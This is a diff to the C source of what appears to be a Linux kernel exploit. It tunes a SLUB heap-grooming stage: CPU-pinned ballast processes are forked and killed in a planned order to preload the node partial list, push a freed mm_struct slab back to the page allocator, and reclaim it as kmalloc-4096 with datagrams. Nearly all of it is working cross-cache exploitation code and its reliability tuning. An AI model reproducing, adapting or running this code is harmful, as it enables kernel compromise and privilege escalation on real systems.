@@ -1431,26 +1431,35 @@ static void memdbg(const char *tag) {
  *  1. Fork 36 fillers before + 36 after the leak child: any slab the leak
  *     lands in is 100% ours (36 consecutive allocations cover a slab
  *     regardless of SLAB_FREELIST_RANDOM slot order / slab offset).
- *  2. Leak succeeds -> fork ballast (576) on parent CPU while the leak child
- *     is parked at the gate and S is still full (ballast cannot enter S).
+ *  2. Leak succeeds -> fork ballast on the parent CPU while the leak child
+ *     is parked at the gate and S is still full (ballast cannot enter S):
+ *       b3: 576 children (pinned parent CPU) for 14 seed slabs,
+ *       b0: 936 children (pinned another CPU) for 24 preload slabs.
  *  3. Release the gate: the leak child is single-threaded (ks_worker joins
  *     its thread pile), so exit_mm() frees its mm on the parent CPU ->
- *     S full->35 => frozen on the parent CPU's cpu_partial (pobjects=1).
+ *     S full->35 => frozen on the parent CPU's cpu_partial.
  *  4. Kill the 72 pre/post fillers: they are pinned to OTHER CPUs, so S's
  *     remaining 35 objects are freed cross-CPU into the frozen slab
  *     (was_frozen path, no list ops) -> S empty & still frozen on parent
  *     CPU.  Other slabs freeze on the other CPUs' cpu_partial lists.
- *  5. Kill 14 seed ballast children (one per distinct full slab, spaced
- *     MM_OBJS apart), pinned to the parent CPU: each first-free freezes its
- *     slab (pobjects +1).  On the 14th, pobjects crosses >13 ->
- *     unfreeze_partials() walks the list newest-first, adds the 13 partial
- *     seeds to node partial (nr_partial>=5), and finally discards empty S
- *     to buddy (inuse==0 && nr_partial >= min_partial).
- *  6. Immediately burst dgrams on the same CPU to claim S as kmalloc-4096.
+ *  5. Preload node partial count: kill 24 b0 seed children (one per distinct
+ *     full slab, spaced MM_OBJS apart) on another CPU.  Each first-free
+ *     freezes its slab (pobjects +1); put_cpu_partial drains whenever old
+ *     pobjects > 13, and a drain leaves at most 14 pages on the CPU list,
+ *     so at least 24-14 = 10 partial (inuse 35) slabs are added to the
+ *     node partial list => nr_partial >= 10 globally.  This makes the S
+ *     discard independent of any stale cpu_partial pobjects / ordering.
+ *  6. Kill 14 b3 seed children on the parent CPU: each first-free freezes
+ *     its slab on the parent CPU, and once 14 pages accumulate the drain
+ *     runs.  S (inuse 0) is processed by unfreeze_partials() with
+ *     nr_partial already >= 10 -> discard_slab -> buddy.
+ *  7. Immediately burst dgrams on the parent CPU to claim S as kmalloc-4096.
  * ------------------------------------------------------------------------- */
 #define FS_FILL_N   36
-#define FS_BALLAST  576
+#define FS_BALL3    576     /* 16 slabs, pinned parent CPU */
+#define FS_BALL0    936     /* 26 slabs, pinned preload CPU */
 #define FS_SEEDS    14
+#define FS_PRELOAD  24
 
 static int run_frozen_s(struct ks_out *o, uint64_t *out_S) {
     int avail[16], na = get_online_cpus(avail, 16);
@@ -1458,8 +1467,9 @@ static int run_frozen_s(struct ks_out *o, uint64_t *out_S) {
     for (int i = 0; i < na; i++)
         if (avail[i] != g_parent_cpu && no < 8) oth[no++] = avail[i];
     if (!no) oth[no++] = g_parent_cpu;
-    printf("[rc] fs: parent_cpu=%d fill=%d ballast=%d seeds=%d other_cpus=",
-           g_parent_cpu, FS_FILL_N, FS_BALLAST, FS_SEEDS);
+    int pre_cpu = oth[0];
+    printf("[rc] fs: parent_cpu=%d preload_cpu=%d fill=%d b3=%d b0=%d seeds=%d preload=%d other_cpus=",
+           g_parent_cpu, pre_cpu, FS_FILL_N, FS_BALL3, FS_BALL0, FS_SEEDS, FS_PRELOAD);
     for (int i = 0; i < no; i++) printf("%s%d", i ? "," : "", oth[i]);
     printf(" t=%llums\n", (unsigned long long)(now_ms() - g_t0));
     fflush(stdout);
@@ -1534,26 +1544,36 @@ static int run_frozen_s(struct ks_out *o, uint64_t *out_S) {
            (unsigned long long)MM_STRIDE);
     fflush(stdout);
 
-    pid_t *bp = calloc(FS_BALLAST, sizeof(pid_t));
-    int bn = 0;
-    if (bp) {
-        for (int i = 0; i < FS_BALLAST; i++) {
+    pid_t *bp0 = calloc(FS_BALL0, sizeof(pid_t));
+    pid_t *bp3 = calloc(FS_BALL3, sizeof(pid_t));
+    int bn0 = 0, bn3 = 0;
+    if (bp3) {
+        for (int i = 0; i < FS_BALL3; i++) {
             pid_t p = fork_sleeper();
             if (p <= 0) break;
-            bp[bn++] = p;
+            bp3[bn3++] = p;
         }
     }
-    int need_b = 72 + (int)MM_OBJS * (FS_SEEDS - 1) + 1;
-    printf("[rc] fs ballast=%d (need>=%d) t=%llums\n", bn, need_b,
-           (unsigned long long)(now_ms() - g_t0));
+    if (bp0) {
+        for (int i = 0; i < FS_BALL0; i++) {
+            pid_t p = fork_sleeper_cpu(pre_cpu);
+            if (p <= 0) break;
+            bp0[bn0++] = p;
+        }
+    }
+    int need3 = 72 + (int)MM_OBJS * (FS_SEEDS - 1) + 1;
+    int need0 = 72 + (int)MM_OBJS * (FS_PRELOAD - 1) + 1;
+    printf("[rc] fs ballast b3=%d(need>=%d) b0=%d(need>=%d) t=%llums\n",
+           bn3, need3, bn0, need0, (unsigned long long)(now_ms() - g_t0));
     fflush(stdout);
-    if (bn < need_b) {
+    if (bn3 < need3 || bn0 < need0) {
         printf("[rc] fs ballast too few -> abort\n");
         if (kgate) kgate[1] = 1;
         waitpid_spin(leak);
         kill_reap_all(pre, npre);
         kill_reap_all(post, npost);
-        kill_reap_all(bp, bn);
+        kill_reap_all(bp3, bn3);
+        kill_reap_all(bp0, bn0);
         return 1;
     }
 
@@ -1615,15 +1635,32 @@ static int run_frozen_s(struct ks_out *o, uint64_t *out_S) {
            (unsigned long long)(now_ms() - tcrit));
     fflush(stdout);
 
-    int sd = 0;
-    for (int k = 0; k < FS_SEEDS; k++) {
+    /* preload node partial on another CPU: >= FS_PRELOAD-14=10 partial slabs */
+    int pd = 0;
+    for (int k = 0; k < FS_PRELOAD; k++) {
         int idx = 72 + (int)MM_OBJS * k;
-        if (idx >= bn) break;
-        pid_t p = bp[idx];
+        if (idx >= bn0) break;
+        pid_t p = bp0[idx];
         if (p <= 0) continue;
         kill(p, SIGKILL);
         waitpid_spin(p);
-        bp[idx] = -1;
+        bp0[idx] = -1;
+        pd++;
+    }
+    printf("[rc] fs preload=%d (cpu%d node partial) t=%llums (%llums since leak)\n",
+           pd, pre_cpu, (unsigned long long)(now_ms() - g_t0),
+           (unsigned long long)(now_ms() - tcrit));
+    fflush(stdout);
+
+    int sd = 0;
+    for (int k = 0; k < FS_SEEDS; k++) {
+        int idx = 72 + (int)MM_OBJS * k;
+        if (idx >= bn3) break;
+        pid_t p = bp3[idx];
+        if (p <= 0) continue;
+        kill(p, SIGKILL);
+        waitpid_spin(p);
+        bp3[idx] = -1;
         sd++;
     }
     printf("[rc] fs seeds=%d (drain+discard S) t=%llums (%llums since leak)\n", sd,
@@ -1649,8 +1686,10 @@ static int run_frozen_s(struct ks_out *o, uint64_t *out_S) {
     *out_S = S;
 
     uint64_t tc = now_ms();
-    kill_reap_all(bp, bn);
-    free(bp);
+    kill_reap_all(bp3, bn3);
+    kill_reap_all(bp0, bn0);
+    free(bp3);
+    free(bp0);
     printf("[rc] fs ballast cleanup done t=%llums (%llums)\n",
            (unsigned long long)(now_ms() - g_t0),
            (unsigned long long)(now_ms() - tc));
